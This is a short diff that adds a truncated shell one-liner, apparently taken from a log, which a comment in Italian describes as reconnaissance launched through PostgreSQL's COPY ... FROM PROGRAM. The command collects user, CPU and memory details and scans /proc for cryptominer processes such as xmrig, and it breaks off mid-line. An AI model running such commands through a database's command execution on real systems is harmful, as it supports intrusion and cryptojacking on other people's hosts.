@@ -1,0 +1,2 @@
+# Ricognizione lanciata con COPY ... FROM PROGRAM (TRONCATA a ~400 caratteri dal log)
+'{ id; echo A; uname -m; echo C; nproc 2>/dev/null; grep -c processor /proc/cpuinfo; grep -m1 "model name" /proc/cpuinfo; echo M; head -1 /proc/meminfo; echo H; grep -i "HugePages_Total" /proc/meminfo; echo R; for p in /proc/[0-9]*; do e=$(readlink $p/exe 2>/dev/null); case "$e" in */ccd|*/pg_wal|*/xmrigMiner|*/xmrig) echo "MINER $(basename $p) $e";; esac; done; echo N; cat /
